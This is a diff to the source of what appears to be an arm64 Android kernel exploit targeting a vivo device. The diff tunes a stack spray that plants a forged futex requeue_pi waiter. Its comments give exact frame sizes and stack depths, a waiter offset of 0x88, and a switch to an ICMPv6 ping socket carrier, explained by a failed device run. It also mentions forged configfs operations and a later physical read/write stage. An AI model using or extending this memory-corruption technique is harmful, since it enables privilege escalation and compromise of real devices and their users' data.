@@ -29,7 +29,8 @@
 //
 // Stack carriers on this kernel:
 //   - sigreturn is UNUSABLE (see SIGRETURN_FPSIMD_WAITER_OFF below)
-//   - MCAST (STACK_WRITER=1) reaches the stale waiter; the build forces it
+//   - MCAST (STACK_WRITER=1) with an ICMPv6 ping carrier reaches the stale
+//     waiter; the build forces it (UDPv6 carrier is 0x50 too deep)
 //
 // Still unverified on device: pipe physrw stage (never reached yet).
 //
@@ -174,15 +175,26 @@
 // Stack-depth convention: depth is measured down from the C syscall-entry
 // SP.  A local at sp+N is at (frame depth - N), not (frame depth + N).
 //
-// MCAST: __arm64_sys_setsockopt(0x10) + __sys_setsockopt(0x80) +
+// MCAST carrier MUST be an ICMPv6 ping socket (SLIDE_MCAST_PROTOCOL =
+// IPPROTO_ICMPV6): pingv6_prot.setsockopt is ipv6_setsockopt DIRECTLY
+// (verified in the Image ops table).  A UDPv6 socket (protocol 0) inserts
+// udpv6_setsockopt (frame 0x50) between sock_common_setsockopt and
+// ipv6_setsockopt, pushing greqs to depth 0x3e0 where the 0x108 stamp can
+// no longer cover the waiter (task/lock never copied) -- this is exactly
+// what the v0.0.7 device run showed (carrier returned EADDRNOTAVAIL but
+// every forged-configfs op read 0: the stale waiter survived untouched).
+//
+// Ping chain: __arm64_sys_setsockopt(0x10) + __sys_setsockopt(0x80) +
 // sock_common_setsockopt(0x40) + ipv6_setsockopt(0x40) +
-// do_ipv6_setsockopt(0x60 + 0x260), with greqs at sp+0x40 = 0x390.
+// do_ipv6_setsockopt(0x60 + 0x260), with greqs at sp+0x40 = depth 0x390.
 //
 // Stale waiter (PD2361, vivo LTO frame layout): __arm64_sys_futex(0xa0) +
 // do_futex(0xd0) + futex_wait_requeue_pi(0x1c0), with tree_entry at
 // sp+0x28 -> A = S - 0x308; the fake waiter spans [S-0x308, S-0x2b0).
-// Therefore the MCAST stamp starts its fake waiter at 0x390 - 0x308 = 0x88.
+// Therefore the MCAST stamp starts its fake waiter at 0x390 - 0x308 = 0x88
+// (window (0x288, 0x390] fully covers it).
 #define MCAST_WAITER_OFF 0x88
+#define SLIDE_MCAST_PROTOCOL IPPROTO_ICMPV6
 // The sigreturn writer cannot reach the stale waiter on this kernel:
 // restore_fpsimd_context's user_fpsimd local sits at depth 0x2c0
 // (__arm64_sys_rt_sigreturn 0x50 + restore_sigframe 0x50 + frame 0x220,
